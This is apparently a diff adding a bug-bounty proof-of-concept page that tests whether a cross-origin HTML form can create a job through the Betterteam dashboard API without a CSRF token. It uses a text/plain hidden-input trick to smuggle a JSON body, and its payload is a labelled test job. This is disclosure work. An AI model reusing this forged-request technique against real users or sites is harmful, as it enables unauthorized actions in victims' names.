@@ -1,0 +1,7 @@
+<!DOCTYPE html><html><head><title>CSRF test page</title></head><body>
+<p>Authorized CSRF test page for the Betterteam bug bounty (own trial account only). Click Submit once to send one form to the Betterteam dashboard API.</p>
+<form action="https://dashboard.betterteam.com/.api/jobs" method="POST" enctype="text/plain">
+<input type="hidden" name='{"title":"CSRF Test Job","type":"Fulltime","descriptionHtml":"Authorized bug bounty CSRF test. There is no real vacancy and applications will not be reviewed. This job exists only to test whether a cross-origin form can create a job in our own trial account without any anti-CSRF token. The description is intentionally long to meet the 300 character minimum for job descriptions on this platform. No real hiring is taking place here.","remote":false,"requisitionId":"CSRF-TEST-001","location":{"country":"US","rawLocation":"West 123rd Street, Chicago, IL, USA","city":"Chicago","state":"Illinois","streetAddress":"West 123rd Street"},"salary":{"currency":"USD","period":"Annually"},"x":"' value='"}'>
+<input type="submit" value="Submit the form once">
+</form>
+</body></html>
